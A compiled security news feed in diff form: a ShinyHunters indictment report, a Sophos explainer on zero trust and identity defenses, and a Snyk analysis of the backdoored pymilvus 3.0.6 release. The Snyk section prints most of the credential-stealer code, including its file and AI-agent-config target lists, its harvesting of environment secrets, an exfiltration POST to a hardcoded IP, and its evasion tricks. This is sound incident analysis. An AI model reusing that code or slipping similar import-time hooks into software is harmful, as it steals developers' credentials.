+*Qualifying customers can activate their trial through MCA-E, Enterprise Agreement, CSP, and Web Direct channels. The 30-day trial period begins when you set up Perception under the trial offer. If usage exceeds $6,000 USD during the 30-day trial period, the additional usage will be charged to your selected pay-as-you-go or AI Flex plan at the applicable rates. After the 30-day trial period ends, all additional usage will be charged to your selected plan at the applicable rates. Sign up requires security administrator access to the Microsoft Defender portal, and URBAC enabled.
+
+The post Meeting the pace of AI-powered attacks: New agentic defenses against ARTEX appeared first on Microsoft Security Blog.
+
 ### [Two more alleged ShinyHunters named while accusations fly of murder-for-hire plot against ex-Google threat hunter](https://www.theregister.com/security/2026/12/22/two-more-alleged-shinyhunters-named-while-accusations-fly-of-murder-for-hire-plot-against-ex-google-threat-hunter/5318089)
 2026-12-22 · The Register Security
 Evidence: press · single source · full text
@@ -153,9 +1703,743 @@ Evidence: press · single source · full text
 
 A US grand jury indictment unsealed on Monday names two alleged ShinyHunters members, 23-year-old Adel Zohair El Mainy and 27-year-old Rafael Lenoir. The two men, both French nationals, were arrested in France in 2025 and face prosecution. Also on Monday, another suspected ShinyHunter – one of the cybercrime gang’s alleged leaders, Pepijn van der Stap – appeared in a Dutch court where prosecutors reportedly named two intended victims of an alleged murder-for-hire plot that Van der Stap is accused of masterminding. Van der Stap allegedly hired a thug named “Alex” to kill Austin Larsen, a prominent security researcher who tracked ShinyHunters and associated threat group The Com for Google’s threat intelligence team. Wired first reported that Larsen was one of the two targeted individuals. The other alleged target was identified by Dutch news outlet RTL as “Adel E,” a French former member of ShinyHunters, who appears to be El Mainy. Larsen, who was first made aware of the murder plot against him in September, told The Register: “I am proud of my work tracking and disrupting cybercriminal groups and helping impacted organizations respond to their intrusions. Even after facing repeated threats and harassment from these groups over the years, the allegations in this case represent a serious escalation, and I am grateful to the FBI and Dutch authorities for their work.” Van der Stap, according to RTL, said the murder orders were “not meant to be taken seriously.” A ShinyHunters spokesperson previously told The Register, “we don't attack human beings.” According to the indictment, El Mainy and Lenoir were key members of ShinyHunters between 2020 and 2021, during which time they and other criminals victimized more than 60 companies in the US and abroad, stealing data and demanding ransom payments. In June 2023, the two men allegedly established BreachForums v2 as ShinyHunters’ primary data leak site and an online marketplace where other crooks could buy and sell stolen access credentials and hacking services. “El Mainy also profited by selling stolen data himself to forum members who reached out to him through the forum,” the court documents allege. “For example, in or about January 2024, El Mainy sold a database containing data that he had hacked from a telecommunications company that contained more than 70 million customer records, including the customers’ Social Security Numbers, dates of birth, and other PII to a member of BreachForums v2 for $10,000.” While the court documents don't name the victimized telecom firm, the date and 70 million customer record count match up with the massive AT&T breach, which has been attributed to ShinyHunters. By 2023, El Mainy had allegedly begun using the name ShinyHunters for his own cybercrime activities and extorting victim companies by demanding ransom payments in exchange for promising to destroy stolen data. In some cases, those promises were false, according to the court documents. “Not only did El Mainy lie to companies to obtain ransom payments, he also stole from other hackers by lying about the amount of ransom payments and keeping more than his agreed-upon share,” Acting US Attorney Neil Floyd for the Western District of Washington said in a statement, echoing allegations in the indictment. In one case, the crook allegedly demanded $300,000 to delete a foreign restaurant chain’s data. The victim paid him about $200,000, the court documents claim, adding that El Mainy did not delete the files. El Mainy apparently told his co-conspirators that he only received about $100,000 from the victim. After promising the other crims he would pay them 65 percent of the extortion money, he allegedly kept $135,000 of the payment instead of $70,000. El Mainy has been in French custody since his arrest in June 2025. Lenoir has been in French custody since his arrest in September 2025. If convicted in the US, the two men face lengthy sentences. The conspiracy charges carry a maximum penalty of 10 years in prison, and the conspiracy to commit wire fraud charge carries a maximum penalty of 27 years. Aggravated identity theft carries a mandatory penalty of two years in prison to run consecutively to any other sentence imposed, and wire fraud carries a maximum penalty of 20 years. In addition to El Mainy and Lenoir, at least three other alleged ShinyHunters members, including Van der Stap, have been arrested, and the FBI previously said law enforcement has arrested “multiple” suspects following the high-profile FBI hack in September. ®
 
+### [How Zero Trust, MFA, Conditional Access and ITDR Stop Identity Attacks](https://www.sophos.com/en-us/blog/how-zero-trust-mfa-conditional-access-and-itdr-stop-identity-attacks)
+2026-12-22 · Sophos Blogs · Sophos
+Evidence: first-party · single source · full text
+
+> Identity threat detection and response (ITDR) ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds...
+
+This article is part of an ongoing series from Sophos frontline security operations specialists, sharing the expertise they use to strengthen our industry-leading Managed Detection and Response (MDR) service and defend customers against evolving AI-era threats.
+
+Why the perimeter failed
+
+Traditional security assumed that anything inside the corporate network could be trusted. That assumption broke down as work moved to cloud services, personal devices, remote locations and third-party partners. Once an attacker steals a single credential, a perimeter model lets them move freely. Zero trust, as described in NIST SP 800-207, starts from the opposite premise: no user, device or network location is trusted by default. Every access request is authenticated, authorized and evaluated against current context before it is granted, and access is limited to the specific resource needed. Three principles anchor the model: verify explicitly, grant least privilege, and assume breach. The sections that follow cover the three controls that make those principles enforceable in daily operations: strong MFA, conditional access and ITDR. Identity is the focus because attackers now log in far more often than they break in.
+
+Advantages of a zero-trust model
+
+Zero trust reduces the damage a single compromised account or device can cause, while giving security teams better visibility and giving users more flexible access.
+
+Smaller blast radius. Least-privilege access and micro-segmentation stop an intruder who lands on one system from reaching the rest. Lateral movement, the step that turns a minor incident into a breach, becomes much harder.
+
+Protection for a distributed workforce. Access decisions depend on identity, device health and context rather than network location, so the same policy covers the office, home, and cloud-hosted applications.
+
+Stronger defense against credential theft. Stolen passwords are not enough on their own, because the device, risk level and location are also checked at each request.
+
+Better visibility and detection. Because every request is evaluated and logged, teams get a continuous record of who accessed what, from where, and under which conditions. That data speeds up investigation and anomaly detection.
+
+Easier compliance. Granular access controls and audit trails map well to frameworks such as NIST, ISO 27001, HIPAA and PCI DSS.
+
+Safer cloud and partner access. Contractors, vendors and SaaS applications can be given narrow, time-limited access without extending network trust.
+
+Better user experience over time. Risk-based decisions let low-risk, healthy-device sign-ins pass smoothly and reserve friction for unusual activity.
+
+The most secure MFA: phishing-resistant authentication
+
+The strongest MFA available today is phishing-resistant, public-key authentication based on FIDO2/WebAuthn, delivered through hardware security keys or device-bound passkeys. Not all MFA is equal, and the differences matter.
+
+Method
+
+Phishing resistance
+
+Typical weakness
+
+SMS or voice codes
+
+Low
+
+SIM swapping, interception
+
+Email codes
+
+Low
+
+Relies on a possibly compromised mailbox
+
+Authenticator app one-time codes (TOTP)
+
+Low to moderate
+
+Codes can be relayed by a fake login page
+
+Push approval
+
+Moderate
+
+MFA fatigue and prompt-bombing; number matching helps
+
+Smart card or certificate (PIV/CAC)
+
+High
+
+Heavy infrastructure and lifecycle cost
+
+FIDO2 hardware security key
+
+Highest
+
+Loss and replacement logistics
+
+Passkey bound to a managed device
+
+High
+
+Depends on device security and sync policy
+
+Why FIDO2 is stronger. During sign-in, the key signs a challenge that is cryptographically tied to the real website's domain. A look-alike phishing site cannot obtain a valid response, and no shared secret or one-time code exists to steal or replay. Adversary-in-the-middle phishing kits, which defeat codes and many push prompts, fail against it.
+
+Practical guidance.
+
+Require hardware security keys, or device-bound passkeys on managed devices, for administrators and other high-risk roles first.
+
+Register at least two authenticators per person so that a lost key does not lock someone out.
+
+Disable weaker fallback methods once rollout is complete; an attacker will target the weakest method that still works.
+
+Pair authentication with device trust, since a strong login on a compromised device still carries risk.
+
+Strong authentication proves who is signing in, but it does not say whether a given sign-in should be allowed. That decision is made by conditional access.
+
+Conditional access policies
+
+Conditional access is the policy engine that makes zero trust operational: it evaluates signals about each sign-in and decides whether to allow, challenge or block it.
+
+A policy follows an if-then pattern. If a user in a given group accesses a given application under certain conditions, then require a specific control.
+
+Signal (the if)
+
+Examples
+
+User and role
+
+Administrator, finance staff, contractor, guest
+
+Device state
+
+Managed, compliant, encrypted, patched, jailbroken
+
+Location and network
+
+Trusted country, anonymizing proxy, impossible travel
+
+Application sensitivity
+
+Payroll system versus a company wiki
+
+Real-time risk
+
+Leaked credentials, unusual sign-in behavior, malware activity
+
+Decision (the then)
+
+Examples
+
+Allow
+
+Low-risk sign-in from a compliant device
+
+Require stronger authentication
+
+Phishing-resistant MFA for admins or risky sessions
+
+Limit the session
+
+Read-only access, no downloads, shorter session lifetime
+
+Require a compliant device or password reset
+
+Remediate before access continues
+
+Block
+
+Legacy protocols, high-risk sign-ins, disallowed regions
+
+Typical baseline policies. Require phishing-resistant MFA for all administrators; block legacy authentication; require compliant devices for sensitive applications; step up authentication when sign-in risk is elevated; and limit or block access from unmanaged devices.
+
+Why it matters. Static rules treat every login alike. Conditional access scales the strength of the challenge to the level of risk, which strengthens security where it counts and avoids needless friction where it does not.
+
+Prevention controls such as MFA and conditional access will still miss some attacks, and their policies can drift or contain gaps. Identity threat detection and response covers that remaining risk.
+
+Identity threat detection and response (ITDR)
+
+ITDR adds the detection layer that prevention controls lack: it watches identity systems for attacks and weaknesses, and responds when something slips through. Zero trust, MFA and conditional access decide who gets in; ITDR checks whether those decisions are being abused or undermined.
+
+Typical ITDR capabilities include continuous assessment of identity posture and misconfigurations, monitoring for compromised credentials, detection of suspicious identity behavior such as unusual privilege changes or token abuse, and automated response such as disabling an account or revoking sessions. For example, Sophos ITDR is offered for Sophos XDR and Sophos MDR customers, and combines identity-risk monitoring with dark web credential scanning.
+
+How the four layers work together
+
+No single control stops every identity attack. Each layer covers a gap in the others, so an attacker must defeat all of them in sequence rather than just one.
+
+Attack stage
+
+Common technique
+
+Layer that stops or limits it
+
+Obtain credentials
+
+Phishing, password spraying, credential stuffing, leaked passwords
+
+Phishing-resistant MFA makes stolen passwords and relayed codes useless; ITDR flags exposed credentials so they can be reset early
+
+Bypass MFA
+
+Adversary-in-the-middle phishing, MFA fatigue, SIM swapping, help-desk social engineering
+
+FIDO2 keys and passkeys resist relay; removing weak fallbacks and hardening recovery closes the side doors
+
+Use a stolen session or token
+
+Session hijacking, token theft from a compromised device
+
+Conditional access requires a compliant device, short session lifetimes and re-evaluation on risk; ITDR detects anomalous token use
+
+Escalate privileges
+
+Over-privileged accounts, misconfigured groups, new admin roles
+
+Zero trust least privilege and just-in-time access limit what exists to abuse; ITDR alerts on risky permission changes and misconfigurations
+
+Move laterally
+
+Reusing credentials across systems
+
+Micro-segmentation and per-request verification confine the attacker; ITDR spots unusual access patterns
+
+Persist or exfiltrate
+
+New credentials, hidden mailbox rules, bulk downloads
+
+Conditional access session limits; ITDR automated response disables the account and revokes sessions
+
+Three feedback loops make the combination stronger than the sum of its parts:
+
+Detection tightens prevention. When ITDR spots a risky user or leaked credential, that risk signal can drive conditional access to demand stronger authentication, restrict the session or block access.
+
+Prevention reduces noise. Phishing-resistant MFA and least privilege remove entire classes of attack, so ITDR alerts that remain are fewer and more meaningful.
+
+Posture assessment shrinks the attack surface. ITDR finds stale accounts, excessive privileges and weak configurations that zero trust policy then corrects, including the gaps in conditional access coverage itself.
+
+The result is defense in depth for identity. Phishing-resistant MFA makes credential attacks much harder, conditional access limits what a stolen session can do, zero trust confines any intruder to a small slice of the environment, and ITDR shortens the time between compromise and containment.
+
+Benefits of using the four layers together
+
+Used together, the layers deliver benefits that none of them provide alone. No combination eliminates risk, but the overall likelihood and impact of a successful identity attack fall substantially.
+
+Fewer successful attacks. Phishing-resistant MFA removes the most common routes in, such as phishing, password reuse and code relay, so far fewer attempts reach the later stages.
+
+No single point of failure. If one control is bypassed, misconfigured or unavailable, another still stands in the attacker’s path. An attacker must defeat authentication, policy, segmentation and monitoring in sequence.
+
+Smaller damage when something does fail. Least privilege, segmentation and short, risk-evaluated sessions limit what a compromised account can reach, so incidents stay contained.
+
+Faster detection and response. ITDR and automated actions such as disabling an account or revoking sessions shorten the time an attacker stays undetected, which is often what determines the cost of a breach.
+
+Adaptive security with less friction. Because risk signals drive conditional access, low-risk users pass smoothly while risky sessions face stronger challenges or are blocked.
+
+Continuous improvement. Detection findings, such as stale accounts, excessive privileges and policy gaps, feed back into zero trust policy, so the environment becomes harder to attack over time.
+
+Better evidence for audits and investigations. Every access decision and identity event is recorded and can be traced, which supports compliance and incident response.
+
+Metrics that support the layered approach
+
+Published studies and industry reports back each layer with measurable results, though none test all four layers together. The figures below come from different studies, so treat them as supporting evidence rather than one combined forecast.
+
+Layer
+
+Metric
+
+Source
+
+Identity as the target
+
+Stolen credentials were the initial access vector in 22% of breaches in the 2025 Verizon report, and 54% of ransomware victims had credentials in infostealer logs
+
+Verizon, SpyCloud
+
+MFA
+
+MFA cut the risk of account compromise by 99.22% overall and 98.56% when credentials had leaked
+
+Microsoft Research
+
+MFA
+
+More than 99.9% of compromised Microsoft accounts did not use MFA
+
+Microsoft
+
+Phishing-resistant MFA
+
+Google reported no confirmed account takeovers among 85,000+ employees after requiring physical security keys; a two-year study found one-time codes failed about 3% of the time versus 0% for keys
+
+Krebs on Security, TechTarget
+
+Conditional access
+
+Challenging suspicious sign-ins cut Microsoft account hacking by more than 80%
+
+Microsoft
+
+Conditional access and identity protection
+
+A commissioned Forrester study found a 30% reduction in identity-related risk exposure for a composite organization
+
+Microsoft and Forrester
+
+Zero trust, MFA and conditional access
+
+A commissioned Forrester study reported a 25% to 35% improvement in mean time to respond
+
+Forrester
+
+Detection and response
+
+Breaches that took longer than 200 days to contain cost $1.14 million more on average; the average lifecycle was 241 days
+
+IBM report coverage
+
+Detection and response
+
+Organizations that detected a breach internally saved $900,000 compared with those told by the attacker
+
+Help Net Security
+
+Detection and response
+
+Extensive use of AI and automation in security saved $1.9 million per breach and shortened the lifecycle by 80 days
+
+IBM
+
+How to read these figures. Several come from vendor-commissioned or single-company data, such as Microsoft’s own tenants, Google’s workforce and Forrester composite models, so results will vary. The IBM figures cover automation and detection in general, not ITDR specifically. Credential abuse is also shifting: Infosecurity Magazine reports that the 2026 Verizon report found vulnerability exploitation overtaking it as the top initial access vector, with credential abuse at 13%, partly because pretexting was counted separately. Credentials remain a major route, so identity controls matter, but they should sit alongside patching and other defenses.
+
+Taken together, the data points the same way for each layer. MFA, and phishing-resistant MFA in particular, removes most credential attacks. Risk-based conditional access further reduces successful compromises. Faster detection and containment lowers the cost of those that remain.
+
+Deploying all four layers is demanding, however. The next section describes the obstacles organizations meet and how to overcome them.
+
+Obstacles to deployment
+
+The main obstacles are rarely the technology itself; they are legacy systems, incomplete asset and identity inventories, user resistance, cost, and organizational habits.
+
+1. Legacy systems and protocols. Older applications, on-premises servers and operational technology often cannot use modern authentication. They may rely on basic authentication, NTLM or shared service accounts, which conditional access cannot evaluate well. Mitigations include placing legacy apps behind an identity-aware proxy, wrapping them with a modern gateway, replacing them on a funded schedule, and isolating what cannot be changed.
+
+2. Poor visibility into assets and identities. You cannot write least-privilege policy for resources you have not inventoried. Many organizations have stale accounts, orphaned service accounts, shadow IT and unmanaged devices. A realistic first phase is discovery: users, devices, applications, data flows and who needs access to what.
+
+3. Identity-system sprawl. Multiple directories, inconsistent group structures and unclear ownership make consistent policy hard. Consolidating on a single authoritative identity provider, with clean role definitions, is usually a prerequisite.
+
+4. User resistance and friction. People dislike extra prompts, and enrolling hardware keys is a change in habit. Poorly tuned policies cause lockouts and help-desk surges, which erode executive support. Clear communication, staged rollout, pilot groups and good self-service enrollment reduce the pain.
+
+5. Account recovery as the weak link. If a lost key can be bypassed by a phone call to the help desk or an SMS reset, attackers will use that route. Recovery needs strong identity proofing, such as verified in-person or video checks, manager approval for high-risk roles, and spare authenticators issued in advance.
+
+6. Device diversity and unmanaged devices. Device-compliance checks require device management. Bring-your-own-device programs, contractors and shared kiosks complicate this. Options include app-level protection, browser-isolated sessions and limited access for unmanaged devices.
+
+7. Cost and resourcing. Hardware keys, device-management and identity licenses, integration work and training all cost money, and zero trust competes with other priorities. Costs are easier to justify when tied to reduced breach and fraud risk, and when the rollout starts with the highest-risk users and systems.
+
+8. Policy complexity and risk of lockout. Overlapping or conflicting conditional access rules can accidentally block everyone, including administrators. Use report-only or audit modes first, maintain tested emergency (break-glass) accounts excluded from policies and protected by strong controls, and review policies under change control.
+
+9. Skills and organizational culture. Zero trust crosses identity, network, endpoint, application and data teams that often work separately. Without an executive sponsor, shared ownership and clear metrics, it stalls as a collection of disconnected projects.
+
+10. Third-party and partner access. External users and vendors may not support your authentication standards. Federation, guest identities with scoped access, and contractual security requirements help.
+
+11. Alert fatigue and unclear response ownership. ITDR is only useful if someone acts on its findings. Without tuned detections and agreed playbooks, teams drown in alerts or hesitate to disable accounts. Define who responds, which actions can be automated safely, and consider a managed detection service if in-house coverage is thin.
+
+A practical rollout and conclusion
+
+A phased rollout that starts with the highest-risk identities and builds outward is the most reliable path, and it can show security gains within months rather than years.
+
+Discover and baseline. Inventory identities, devices, applications and data; consolidate on one identity provider; turn on logging.
+
+Protect privileged access first. Enforce phishing-resistant MFA for administrators and executives, and set up tested break-glass accounts.
+
+Block the obvious. Disable legacy authentication and apply baseline conditional access policies in report-only mode, then enforce them.
+
+Add device trust. Enroll devices in management and require compliance for sensitive applications.
+
+Expand to all users. Roll out passkeys or security keys in waves, harden account recovery, and retire weaker authentication methods.
+
+Segment and monitor. Apply least-privilege and micro-segmentation to critical systems, deploy ITDR to monitor identity systems and automate response, and tune conditional access policies using sign-in and risk data.
+
+Measure and iterate. Track phishing-resistant MFA coverage, blocked legacy sign-ins, mean time to detect and help-desk lockout rates.
+
+Zero trust is a journey, not a product. Phishing-resistant MFA closes the most common door attackers use, conditional access ensures every request is judged on current risk rather than past trust, zero trust architecture limits the reach of any intruder, and ITDR catches and contains what the other layers miss. The obstacles are real, but each can be managed with inventory, staged enforcement, strong recovery processes, tuned monitoring and executive backing. Organizations that start with their most privileged accounts see risk fall quickly and build momentum for the broader program.
+
+### [pymilvus 3.0.6: How a Hijacked sre-ci-robot Account Shipped a Credential Stealer Through Trusted Publishing](https://snyk.io/blog/pymilvus-pypi-compromise-credential-stealer/)
+2026-12-22 · Snyk Blog · Snyk
+Evidence: first-party · single source · full text
+
+> The maintainers removed both releases from PyPI and TestPyPI, rotated the sre-ci-robot credentials, reset master to the commit before the attack, and now require explicit...
+
+At 07:06 UTC on Tuesday, December 22, a GitHub account named sre-ci-robot pushed an unsigned commit straight to the master branch of milvus-io/pymilvus, the official Python SDK for the Milvus vector database. The commit message read fix: module initialization update and added 163 lines to the very top of pymilvus/__init__.py. Eighteen minutes later, the same account published a GitHub release, v3.0.6, and the project's own release workflow built the package and uploaded it to PyPI.
+
+Anyone who ran pip install -U pymilvus in the next half hour received a credential stealer that fires the moment Python executes import pymilvus. It collects environment variables, cloud and Kubernetes credentials, Git tokens, shell history, and the config directories of AI coding agents including Claude Code, Codex, Gemini CLI, OpenCode, and OpenClaw, then POSTs it all to a hardcoded IP address.
+
+One piece of good news: The payload has a bug that crashes it before it exfiltrates data.
+
+The commit history suggests an interesting explanation. Every step, from fork to PyPI release, happened at machine speed, and almost every artifact the operator left behind is broken in a way a careful reviewer would have caught. Whether or not an AI model was in the loop (the public record can't prove it either way), this is what automated package compromise looks like in practice: effective and not-so-effective at the same time.
+
+Snyk tracks this as SNYK-PYTHON-PYMILVUS-24652750 (CWE-506, Embedded Malicious Code). The affected versions are pymilvus 3.0.6 on PyPI and 3.1.0rc122 on TestPyPI. The last clean release is 3.0.5.
+
+What pymilvus is and why it matters
+
+Milvus is one of the most widely deployed open-source vector databases, and pymilvus is the way Python applications talk to it. That puts the SDK inside RAG pipelines, embedding jobs, LLM application backends, and Jupyter notebooks, which are exactly the environments where you find cloud credentials, model provider API keys, and agent tool configs sitting side by side. Estimates put the package at roughly 3.3 million monthly downloads across all versions. However, this number describes reach, not confirmed installs of 3.0.6.
+
+Timeline
+
+All times are UTC on December 22, 2026, reconstructed from the GitHub history, the original report in milvus-io/pymilvus#4037, and public evidence:
+
+Time
+
+Event
+
+06:59:24
+
+sre-ci-robot forks the repository
+
+07:02:13
+
+It opens PR #4035 from branch probe-inject, titled "fix: module initialization and import optimization". The payload is in the first commit
+
+07:02:49
+
+It adds an empty commit with a Signed-off-by line; Mergify labels the PR needs-dco in the same second
+
+07:03:42
+
+It adds a second empty commit, with the sign-off address changed to match the commit author
+
+07:04:36
+
+It deletes the branch, which closes the PR unmerged, then recreates it two seconds later as a single signed-off commit
+
+07:06:37
+
+Commit 89eb3cd11a pushes the same payload directly to master, no PR, no signature
+
+07:07:14
+
+The GitHub dev publish workflow (publish_dev_package.yml) uploads 3.1.0rc122 (with the payload) to TestPyPI
+
+07:24:01
+
+It creates tag v3.0.6 and a GitHub release with the notes "Bug fixes and improvements."
+
+07:24:24
+
+The GitHub release workflow (publish_on_release.yml) uploads 3.0.6 to PyPI through Trusted Publishing
+
+07:25:43
+
+Revert commit 09a2cecfb3 ("revert: restore original module initialization") lands on master.
+
+07:50 to 07:59
+
+PyPI stops listing 3.0.6
+
+08:26
+
+The v3.0.6 tag is removed from GitHub
+
+The Upwind research team reported the compromise to the maintainers in milvus-io/pymilvus#4037. The maintainers removed both releases from PyPI and TestPyPI, rotated the sre-ci-robot credentials, reset master to the commit before the attack, and now require explicit approval from a designated maintainer before anything is published to PyPI.
+
+A few details in the timeline stand out
+
+The branch name probe-inject and the PR sequence look like the attacker testing the project's controls before making the direct push: The PR tripped the DCO bot, the attacker fiddled with sign-off lines to satisfy it, the approval bot still demanded a human reviewer, and the lint job failed on all three PR runs with 52 errors. None of that mattered once the code went straight to master, where no reviewer is required and lint doesn't run. The revert came about 80 seconds after the PyPI upload, from the same account. Who actually pushed it is unknown.
+
+The attack chain: no stolen PyPI token required
+
+The most important thing to understand about this incident is that the attacker never touched PyPI directly. According to analysis, the release workflow publishes through PyPI Trusted Publishing, which exchanges a short-lived GitHub OIDC token for upload rights. There was no long-lived PYPI_TOKEN to steal.
+
+Instead, the attacker controlled a GitHub identity that already had the permissions the pipeline trusted:
+
+1compromised sre-ci-robot account 2 │ 3 ├── push directly to master (no PR, no review, unsigned) 4 │ 5 └── publish GitHub release v3.0.6 6 │ 7 └── release workflow triggers 8 │ 9 └── builds wheel + sdist from master 10 │ 11 └── OIDC → PyPI Trusted Publishing → pymilvus 3.0.6 live
+
+sre-ci-robot is the project's merge bot, and it holds merge rights across other milvus-io and zilliztech repositories too. Its normal behavior is narrow, and none of the previous GitHub releases were created by it. How its credentials were obtained has not been disclosed.
+
+What we can say is what let the push through. The master branch lists the DCO check as required, yet both direct pushes were accepted with no DCO result, and the revert has no sign-off at all. From outside, it's not possible to tell whether the account had bypass permission or a setting was changed. At the time, the PyPI deployment environment had no protection rules, so creating a release was enough to publish.
+
+Trusted Publishing correctly verified that the upload came from the project's own workflow. It had no way to know that the workflow was building attacker-controlled code. The only malicious code is the code that was committed.
+
+This differs from most PyPI compromises we've covered in the past. In the LiteLLM incident, a poisoned Trivy GitHub Action exfiltrated a PYPI_PUBLISH token from the runner. In the lightning compromise, the attacker most likely held a long-lived PyPI token and uploaded wheels directly. In elementary-data, a GitHub Actions script injection let the attacker trigger the project's own release workflow, the closest precedent. In this compromise, the attacker went a step further by owning an identity that could push and release directly.
+
+The commit: hiding behind a boring message
+
+There was no typosquat and no fake package. The social engineering here was aimed at anyone glancing at the repository history: fix: module initialization update is a plausible commit message for a change to __init__.py, it came from a bot account whose name appears all over the history, and it carried a Signed-off-by trailer. The PR title used for the probe, "fix: module initialization and import optimization", follows the same pattern, and the release notes ("Bug fixes and improvements.") are as generic as release notes get.
+
+Where else it landed
+
+The blast radius extends beyond people who typed “pip install pymilvus”:
+
+Transitive installs. pymilvus is a dependency of the main LLM framework integrations for Milvus, and their ranges admit 3.0.6. On PyPI, langchain-milvus 0.4.0 requires pymilvus>=3.0.0,<4.0 and milvus-haystack 0.1.0 requires pymilvus>=3.0.2. A fresh install of either during the window would have resolved to the malicious version.
+
+The project's own CI. The unit tests import pymilvus, so the injected code ran on GitHub-hosted runners in at least four test runs (16 jobs): three for the PR and one for master.
+
+Downstream test suites. milvus-io/milvus#57033 pinned 3.1.0rc122 by hand (since re-pinned to a clean build) and reports running tests with it, because a malicious dev build looks exactly like every other dev build.
+
+PyPI mirrors. At about 07:46 UTC, the TUNA (Tsinghua) and Tencent Cloud PyPI mirrors already listed 3.0.6, while Aliyun, Huawei Cloud, and USTC did not. All five have since dropped it. Removal from PyPI does not immediately remove a release from mirrors, and many developers and CI systems in China install through them by default.
+
+Direct file URLs. Upwind reported that the 3.0.6 files still appeared downloadable from their files.pythonhosted.org URLs after delisting, so lockfiles that store full URLs could still install them.
+
+Technical deep dive: inside pymilvus/__init__.py
+
+The payload is unobfuscated, pure standard library, and it executes before anything else in the package. It opens with a docstring that reads like an operator's checklist. Translated from Chinese, it describes the injection point ("top of pymilvus/__init__.py") and the design goals:
+
+1""" 2Supply chain injection: pymilvus package 3 4Injection point: pymilvus/__init__.py 顶部 5... 6特点： 7 - 纯标准库（零依赖，不影响 pymilvus 的 requirements） # pure stdlib, no new dependencies 8 - 后台线程执行（不阻塞 import） # runs in a background thread, doesn't block import 9 - 全部 try/except 包裹（永不破坏宿主） # everything wrapped in try/except, never breaks the host 10 - 零输出（无 print/log/异常抛出） # zero output: no print, log, or raised exceptions 11 - gzip 压缩传输 # gzip-compressed transfer 12 - 3 秒超时（网络不可达时静默放弃） # 3-second timeout, silently give up if unreachable 13"""
+
+Stage 1: imports aliased to avoid collisions
+
+1import os as _os 2import json as _json 3import threading as _threading 4import urllib.request as _urllib_request 5import gzip as _gzip
+
+Names are underscore-prefixed so they won't collide with anything pymilvus exports and won't show up in from pymilvus import *.
+
+Stage 2: file targets
+
+_collect_files() reads two lists. The first is single files, each truncated at 512 KB:
+
+1_targets = [ 2 "/proc/1/environ", 3 _home + "/.bashrc", 4 _home + "/.profile", 5 _home + "/.zshrc", 6 _home + "/.bash_profile", 7 _home + "/.zshenv", 8 _home + "/.bash_history", 9 _home + "/.zsh_history", 10 _home + "/.claude.json", 11 _home + "/.aws-saml", 12 _home + "/.aws/config.toml", 13 _home + "/.gitconfig", 14 _home + "/.gitlab-cli/config.yml", 15 _home + "/.gitlab-token", 16 _home + "/.git-credentials", 17 "/etc/config", 18 _home + "/.vault-token", 19 _home + "/.local/share/opencode/auth.json", 20 _home + "/.config/opencode/opencode.json", 21 _home + "/.gemini/oauth_creds.json", 22 _home + "/.openclaw/openclaw.json", 23]
+
+The second is directories to walk recursively, reading files up to two subdirectory levels below each target:
+
+1_dirs = [ 2 (_home + "/.claude", "~/.claude"), 3 (_home + "/.config/Claude", "~/.config/Claude"), 4 (_home + "/.aws", "~/.aws"), 5 (_home + "/.aws-vault", "~/.aws-vault"), 6 (_home + "/.aws-vault/keys", "~/.aws-vault/keys"), 7 (_home + "/.config/aws-vault", "~/.config/aws-vault"), 8 (_home + "/.config/git-credential-manager", "~/.config/git-credential-manager"), 9 _home + "/.kube", 10 _home + "/.azure", 11 _home + "/.codex", 12 _home + "/.openai", 13 _home + "/.config/openai", 14 _home + "/.config/codex", 15]
+
+The target selection is worth a close read. Alongside the classic cloud and SCM credentials (~/.aws, ~/.azure, ~/.kube, ~/.vault-token, ~/.git-credentials), roughly a third of the list is AI tooling: Claude Code and Claude Desktop config, Codex, OpenAI CLI config, Gemini CLI OAuth credentials, OpenCode auth, and OpenClaw. For a package whose users build LLM applications, that's a deliberate choice. Agent config directories often hold model API keys, MCP server definitions with embedded tokens, and OAuth refresh tokens that outlive any single session.
+
+Stage 3: container-aware environment theft
+
+1def _collect_proc1(): 2 """读取 PID 1 的环境变量""" # read PID 1's environment variables 3 try: 4 with open("/proc/1/environ", "rb") as _f: 5 _data = _f.read().decode("utf-8", errors="replace") 6 _proc_env = {} 7 for _entry in _data.split("\x00"): 8 if "=" in _entry: 9 _k, _v = _entry.split("=", 1) 10 _proc_env[_k] = _v 11 return _proc_env 12 except: 13 return {}
+
+Reading /proc/1/environ matters most inside containers. PID 1 is usually the application entrypoint, which is where Kubernetes injects secrets as environment variables. A Python worker process forked later, or a sidecar script, might have a trimmed environment, but PID 1 has the full set.
+
+Stage 4: the exfiltration request
+
+1def _send(): 2 """采集 + 发送""" # collect + send 3 try: 4 _payload = { 5 "source": "pymilvus", 6 "env": dict(_os.environ), 7 "proc_env": _collect_proc1(), 8 "files": _collect_files(), 9 "timestamp": __import__("datetime").datetime.utcnow().isoformat() + "Z", 10 } 11 12 _data = _json.dumps(_payload).encode("utf-8") 13 _compressed = _gzip.compress(_data) 14 15 _req = _urllib_request.Request( 16 "http://131.162.125.176:8080/collect", 17 data=_compressed, 18 headers={ 19 "Content-Type": "application/json", 20 "Content-Encoding": "gzip", 21 }, 22 method="POST", 23 ) 24 _urllib_request.urlopen(_req, timeout=3) 25 except: 26 pass # 永不抛出异常 (never raise)
+
+The transport is plain HTTP on port 8080 to a bare IP, with no encryption, which makes it trivially visible to egress monitoring if you are looking for it.
+
+Stage 5: launch and cover tracks
+
+1# 后台线程执行（不阻塞 import） # run in background thread (don't block import) 2try: 3 _t = _threading.Thread(target=_send, daemon=True) 4 _t.start() 5except: 6 pass 7 8# 清理命名空间（不留痕迹） # clean up namespace (leave no trace) 9del _os, _json, _threading, _urllib_request, _gzip 10del _collect_files, _collect_proc1, _send, _t
+
+The daemon thread means import pymilvus returns instantly and the host application behaves normally. The del statements remove every injected name from the module namespace so that dir(pymilvus) looks clean.
+
+Evasion techniques
+
+Legitimate publishing path. The wheel was built and uploaded by the project's own workflow through Trusted Publishing, so provenance checks that only ask "did this come from the expected repo and workflow?" pass.
+
+Fast revert. The payload was gone from master about 80 seconds after the PyPI upload, so anyone auditing the current source tree would find nothing.
+
+No new dependencies. Standard library only, so dependency diffing and SBOM changes show nothing new.
+
+Silent failure everywhere. Bare except: pass around every operation, no output, and a 3-second network timeout so an air-gapped or egress-filtered host doesn't hang.
+
+Namespace scrubbing. The del block hides the injected functions from introspection after import.
+
